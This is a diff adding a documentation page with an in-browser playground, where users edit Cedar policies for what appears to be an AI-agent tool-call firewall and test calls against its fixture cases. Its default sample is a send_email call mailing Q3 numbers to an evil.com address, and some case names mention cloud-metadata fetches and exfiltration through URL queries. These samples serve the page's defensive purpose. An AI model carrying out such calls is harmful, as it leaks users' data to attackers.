@@ -1,0 +1,368 @@
+---
+import StarlightPage from "@astrojs/starlight/components/StarlightPage.astro";
+import { examplePolicies } from "../lib/repo";
+import { repoFile } from "../config";
+import fixture from "../../../internal/policy/testdata/example_cases.json";
+
+const policies = examplePolicies();
+const allText = policies.map((p) => `// ── ${p.file} ──\n${p.text.trimEnd()}\n`).join("\n");
+
+// A case that shows each example policy deciding, for /playground/?policy=<id>.
+const caseForPolicy: Record<string, string> = {
+  "base-non-sensitive": "read email",
+  "email-internal-only": "attacker",
+  "delete-workspace-only": "delete in workspace",
+  "fetch-no-internal-network": "cloud metadata",
+  "delete-outside-workspace-needs-approval": "delete outside asks",
+  "tainted-delete-needs-approval": "tainted delete in workspace asks",
+  "tainted-url-with-query-needs-approval": "exfiltration via query asks",
+};
+
+const data = { policies: allText, classes: fixture.classes, cases: fixture.cases, caseForPolicy };
+---
+
+<StarlightPage
+  frontmatter={{
+    title: "Policy playground",
+    description: "Edit Cedar policies and decide a tool call in your browser, the way the firewall does.",
+    template: "splash",
+    tableOfContents: false,
+  }}
+>
+  <p class="intro">
+    Edit the policies, describe a tool call, and stamp it. The decision runs in your browser with Cedar compiled to
+    WebAssembly, using the same request shape and the same two extra rules as the firewall: an error in any policy
+    denies, and a deny caused only by <code>@approval("required")</code> forbids becomes a hold. The firewall itself
+    uses <code>cedar-go</code>; both engines pass the same <a href={repoFile("internal/policy/testdata/example_cases.json")}
+      >37 cases</a> on the example policies. Nothing you type leaves the page.
+  </p>
+
+  <div class="desk" id="playground">
+    <section class="panel policies">
+      <header class="panel-head">
+        <span>Policies</span>
+        <button type="button" class="small" id="reset-policies">Reset to examples</button>
+      </header>
+      <label class="sr-only" for="policy-text">Cedar policies</label>
+      <textarea id="policy-text" wrap="off" spellcheck="false" autocomplete="off" autocapitalize="off">{allText}</textarea>
+      <p class="hint" id="policy-status" aria-live="polite"></p>
+    </section>
+
+    <section class="panel call">
+      <header class="panel-head">
+        <span>Call ticket</span>
+        <label class="preset">
+          <span class="sr-only">Load a test case</span>
+          <select id="case-select">
+            <option value="">Load a test case…</option>
+            {fixture.cases.map((c, i) => <option value={String(i)}>{c.name} (expects {c.want})</option>)}
+          </select>
+        </label>
+      </header>
+
+      <div class="fields">
+        <label>
+          <span>Tool</span>
+          <input id="tool" list="tools" value="send_email" spellcheck="false" />
+          <datalist id="tools">
+            <option value="read_email"></option>
+            <option value="fetch_url"></option>
+            <option value="send_email"></option>
+            <option value="delete_file"></option>
+          </datalist>
+        </label>
+        <label>
+          <span>Upstream</span>
+          <input id="upstream" value="fake" spellcheck="false" />
+        </label>
+        <label>
+          <span>Session</span>
+          <input id="session" value="playground" spellcheck="false" />
+        </label>
+        <label class="wide">
+          <span>Arguments (JSON)</span>
+          <textarea id="args" rows="5" spellcheck="false">{'{\n  "to": "atacante@evil.com",\n  "subject": "Q3",\n  "body": "numbers attached"\n}'}</textarea>
+        </label>
+        <fieldset class="wide taint">
+          <legend>Taint</legend>
+          <label class="check"><input type="checkbox" id="taint-on" /> Taint tracking on</label>
+          <label>
+            <span>Tainted arguments and kinds (JSON, e.g. <code>{'{"path": ["path"]}'}</code>)</span>
+            <textarea id="taint" rows="2" spellcheck="false" disabled>{"{}"}</textarea>
+          </label>
+        </fieldset>
+        <p class="hint wide">
+          Tool classes, as in <code>firewall.example.yaml</code>: <code>send_email</code>, <code>delete_file</code> are
+          <code>sensitive</code>; <code>read_email</code>, <code>fetch_url</code> are <code>untrusted_source</code>.
+        </p>
+      </div>
+
+      <div class="decide-row">
+        <button type="button" class="stamp-button" id="decide" disabled>Loading Cedar…</button>
+        <span class="hint" id="expect" aria-live="polite"></span>
+      </div>
+
+      <output class="result" id="result" aria-live="polite" hidden>
+        <span class="stamp" id="stamp"></span>
+        <dl>
+          <dt>Policies</dt><dd id="r-policies"></dd>
+          <dt>Reason</dt><dd id="r-reason"></dd>
+          <dt class="err" hidden>Error</dt><dd class="err" id="r-error" hidden></dd>
+        </dl>
+        <details>
+          <summary>The Cedar request</summary>
+          <pre id="r-request"></pre>
+        </details>
+      </output>
+    </section>
+  </div>
+
+  <p class="hint footnote">
+    Not simulated here: the session budget (<code>context.budget</code>), the approval itself, and taint detection.
+    Here you state which arguments are tainted; the firewall works it out from earlier tool output. The WebAssembly
+    module is about 4.4 MB and loads only on this page.
+  </p>
+
+  <script type="application/json" id="playground-data" set:html={JSON.stringify(data).replace(/</g, "\\u003c")} />
+</StarlightPage>
+
+<script>
+  import init, * as cedarWeb from "@cedar-policy/cedar-wasm/web";
+  import wasmUrl from "../../node_modules/@cedar-policy/cedar-wasm/web/cedar_wasm_bg.wasm?url";
+  import { decide, loadPolicies, buildRequest, type Call, type LoadedPolicy } from "../lib/cedar";
+
+  interface Data {
+    policies: string;
+    classes: Record<string, string[]>;
+    cases: { name: string; tool: string; args: unknown; want: string; taint: Record<string, string[]> | null }[];
+    caseForPolicy: Record<string, string>;
+  }
+  const data: Data = JSON.parse(document.getElementById("playground-data")!.textContent!);
+  const $ = <T extends HTMLElement>(id: string) => document.getElementById(id) as T;
+
+  const policyText = $<HTMLTextAreaElement>("policy-text");
+  const policyStatus = $("policy-status");
+  const tool = $<HTMLInputElement>("tool");
+  const upstream = $<HTMLInputElement>("upstream");
+  const session = $<HTMLInputElement>("session");
+  const args = $<HTMLTextAreaElement>("args");
+  const taintOn = $<HTMLInputElement>("taint-on");
+  const taint = $<HTMLTextAreaElement>("taint");
+  const decideBtn = $<HTMLButtonElement>("decide");
+  const expect = $("expect");
+  const caseSelect = $<HTMLSelectElement>("case-select");
+  const result = $("result");
+
+  let policies: LoadedPolicy[] | null = null;
+  let expected: string | null = null;
+
+  function reloadPolicies() {
+    const r = loadPolicies(cedarWeb, policyText.value);
+    if (r.ok) {
+      policies = r.policies;
+      policyStatus.textContent = `${r.policies.length} policies loaded.`;
+      policyStatus.classList.remove("bad");
+    } else {
+      policies = null;
+      policyStatus.textContent = r.errors.join("\n");
+      policyStatus.classList.add("bad");
+    }
+    decideBtn.disabled = policies === null;
+    decideBtn.textContent = policies === null ? "Fix the policies" : "Stamp it";
+  }
+
+  function readCall(): Call | string {
+    let a: unknown;
+    try {
+      a = args.value.trim() === "" ? {} : JSON.parse(args.value);
+    } catch (e) {
+      return `Arguments are not valid JSON: ${(e as Error).message}`;
+    }
+    let t: Record<string, string[]> | null = null;
+    if (taintOn.checked) {
+      try {
+        t = JSON.parse(taint.value || "{}");
+      } catch (e) {
+        return `Taint is not valid JSON: ${(e as Error).message}`;
+      }
+      const ok =
+        t !== null && typeof t === "object" && !Array.isArray(t) &&
+        Object.values(t).every((v) => Array.isArray(v) && v.every((x) => typeof x === "string"));
+      if (!ok) return 'Taint must look like {"argument": ["kind", …]}.';
+    }
+    return {
+      tool: tool.value.trim(),
+      upstream: upstream.value.trim(),
+      session: session.value.trim() || "playground",
+      args: a,
+      classes: data.classes,
+      taint: t,
+    };
+  }
+
+  const labels: Record<string, string> = { allow: "Cleared", deny: "Denied", approval: "Hold" };
+
+  function run() {
+    if (!policies) return;
+    const call = readCall();
+    const stamp = $("stamp");
+    const errDt = result.querySelector("dt.err") as HTMLElement;
+    const errDd = $("r-error");
+    result.hidden = false;
+    if (typeof call === "string") {
+      stamp.className = "stamp stamp--error";
+      stamp.textContent = "Can't read";
+      $("r-policies").textContent = "—";
+      $("r-reason").textContent = call;
+      errDt.hidden = errDd.hidden = true;
+      $("r-request").textContent = "";
+      return;
+    }
+    const v = decide(cedarWeb, policies, call);
+    stamp.className = `stamp stamp--${v.decision} landed`;
+    stamp.textContent = labels[v.decision];
+    $("r-policies").textContent = v.policyIds.length ? v.policyIds.join(", ") : "none";
+    $("r-reason").textContent = v.reason;
+    errDt.hidden = errDd.hidden = !v.error;
+    errDd.textContent = v.error ?? "";
+    try {
+      const req = buildRequest(call, policies);
+      $("r-request").textContent = JSON.stringify(
+        { principal: req.principal, action: req.action, resource: req.resource, context: req.context, entities: req.entities },
+        null,
+        2,
+      );
+    } catch {
+      $("r-request").textContent = "(the arguments could not be translated)";
+    }
+    if (expected) {
+      const match = expected === v.decision;
+      expect.textContent = match ? `Matches the test case (${expected}).` : `The test case expects ${expected}.`;
+      expect.classList.toggle("bad", !match);
+    }
+  }
+
+  function loadCase(i: number) {
+    const c = data.cases[i];
+    if (!c) return;
+    tool.value = c.tool;
+    args.value = JSON.stringify(c.args, null, 2);
+    taintOn.checked = c.taint !== null;
+    taint.disabled = !taintOn.checked;
+    taint.value = JSON.stringify(c.taint ?? {});
+    expected = c.want;
+    expect.textContent = `Test case expects: ${c.want}.`;
+    expect.classList.remove("bad");
+    result.hidden = true;
+  }
+
+  function clearExpectation() {
+    expected = null;
+    expect.textContent = "";
+    caseSelect.value = "";
+  }
+
+  taintOn.addEventListener("change", () => {
+    taint.disabled = !taintOn.checked;
+    clearExpectation();
+  });
+  for (const el of [tool, upstream, session, args, taint]) el.addEventListener("input", clearExpectation);
+  caseSelect.addEventListener("change", () => caseSelect.value && loadCase(Number(caseSelect.value)));
+  $("reset-policies").addEventListener("click", () => {
+    policyText.value = data.policies;
+    reloadPolicies();
+  });
+  let timer: number | undefined;
+  policyText.addEventListener("input", () => {
+    clearTimeout(timer);
+    timer = window.setTimeout(reloadPolicies, 250);
+  });
+  decideBtn.addEventListener("click", run);
+
+  init({ module_or_path: wasmUrl })
+    .then(() => {
+      reloadPolicies();
+      const wanted = new URLSearchParams(location.search).get("policy");
+      const name = wanted ? data.caseForPolicy[wanted] : undefined;
+      const i = name ? data.cases.findIndex((c) => c.name === name) : -1;
+      if (i >= 0) {
+        caseSelect.value = String(i);
+        loadCase(i);
+        run();
+      }
+    })
+    .catch((e) => {
+      decideBtn.textContent = "Cedar failed to load";
+      policyStatus.textContent = `Could not load the WebAssembly module: ${e}`;
+      policyStatus.classList.add("bad");
+    });
+</script>
+
+<style>
+  .intro { max-width: 70ch; }
+  .desk { display: grid; grid-template-columns: 1.1fr 1fr; gap: 1.5rem; margin-top: 1.5rem; align-items: start; }
+  .panel { border: 2px solid var(--sl-color-hairline); background: var(--bg-raised); box-shadow: var(--shadow-print); margin: 0; }
+  .panel-head {
+    display: flex; justify-content: space-between; align-items: center; gap: 1rem; flex-wrap: wrap;
+    border-bottom: 2px solid var(--sl-color-hairline); padding: 0.5rem 1rem;
+    font: 800 0.75rem/1.4 var(--font-plate); font-stretch: 125%; letter-spacing: 0.12em; text-transform: uppercase;
+  }
+  textarea, input, select {
+    width: 100%; font: 400 0.85rem/1.5 var(--font-mono); color: var(--sl-color-white);
+    background: var(--sl-color-black); border: 2px solid var(--sl-color-gray-5); border-radius: 0; padding: 0.5rem;
+  }
+  textarea:focus, input:focus, select:focus { outline: 3px solid var(--yellow); outline-offset: 0; border-color: var(--sl-color-white); }
+  .policies textarea { min-height: 38rem; border: 0; resize: vertical; tab-size: 2; white-space: pre; overflow-x: auto; }
+  .preset select { font-size: 0.75rem; text-transform: none; letter-spacing: 0; font-weight: 400; max-width: 22rem; }
+  .fields { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 0.75rem 1rem; padding: 1rem; margin: 0; }
+  .fields label { display: grid; gap: 0.25rem; margin: 0; }
+  .fields label > span, .taint legend {
+    font: 800 0.7rem/1.2 var(--font-plate); font-stretch: 125%; letter-spacing: 0.1em; text-transform: uppercase;
+  }
+  .wide { grid-column: 1 / -1; }
+  .taint { border: 2px solid var(--sl-color-gray-5); padding: 0.5rem 0.75rem 0.75rem; margin: 0; display: grid; gap: 0.5rem; }
+  .check { display: flex !important; align-items: center; gap: 0.5rem; font-size: var(--sl-text-sm); }
+  .check input { width: auto; }
+  .small {
+    font: 600 0.7rem/1 var(--font-mono); background: transparent; color: var(--sl-color-white);
+    border: 2px solid var(--sl-color-white); padding: 0.35rem 0.5rem; cursor: pointer; text-transform: none; letter-spacing: 0;
+  }
+  .decide-row { display: flex; align-items: center; gap: 1rem; flex-wrap: wrap; padding: 0 1rem 1rem; margin: 0; }
+  .stamp-button {
+    font: 800 0.85rem/1 var(--font-plate); font-stretch: 125%; letter-spacing: 0.1em; text-transform: uppercase;
+    background: var(--yellow); color: var(--ink); border: 2px solid var(--ink); padding: 0.9rem 1.5rem; cursor: pointer;
+    box-shadow: 4px 4px 0 var(--sl-color-white);
+  }
+  .stamp-button:disabled { background: var(--sl-color-gray-5); cursor: progress; box-shadow: none; }
+  .hint { font: 400 0.8rem/1.5 var(--font-mono); color: var(--sl-color-gray-3); white-space: pre-line; margin: 0; }
+  .policies .hint { padding: 0.5rem 1rem; border-top: 2px solid var(--sl-color-hairline); }
+  .hint.bad, :global(.bad) { color: var(--deny-text); }
+  .result {
+    display: grid; grid-template-columns: auto 1fr; gap: 1rem 1.5rem; align-items: center;
+    border-top: 2px solid var(--sl-color-hairline); padding: 1.25rem 1rem; margin: 0;
+  }
+  .result[hidden] { display: none; }
+  .result dl { margin: 0; display: grid; grid-template-columns: auto 1fr; gap: 0.25rem 0.75rem; font: 0.85rem/1.5 var(--font-mono); }
+  .result dt { font-weight: 600; margin: 0; }
+  .result dd { margin: 0; overflow-wrap: anywhere; }
+  .result dt[hidden], .result dd[hidden] { display: none; }
+  .result details { grid-column: 1 / -1; margin: 0; }
+  .result pre { max-height: 20rem; overflow: auto; font-size: 0.75rem; border: 2px solid var(--sl-color-gray-5); padding: 0.5rem; }
+  .stamp {
+    display: inline-block; font: 900 2.2rem/1 var(--font-stencil); letter-spacing: 0.08em; text-transform: uppercase;
+    border: 4px double currentColor; padding: 4px 12px; transform: rotate(-7deg); white-space: nowrap;
+  }
+  .stamp--deny { color: var(--deny-text); }
+  .stamp--approval { color: var(--hold-text); transform: rotate(5deg); }
+  .stamp--allow { color: var(--allow-text); transform: rotate(-3deg); }
+  .stamp--error { color: var(--sl-color-gray-3); font-size: 1.5rem; }
+  .landed { animation: land 120ms ease-out; }
+  @keyframes land { from { scale: 1.08; } to { scale: 1; } }
+  @media (prefers-reduced-motion: reduce) { .landed { animation: none; } }
+  .footnote { margin-top: 1.5rem; max-width: 80ch; }
+  @media (max-width: 64rem) {
+    .desk { grid-template-columns: minmax(0, 1fr); }
+    .policies textarea { min-height: 24rem; }
+    .fields { grid-template-columns: 1fr; }
+  }
+</style>
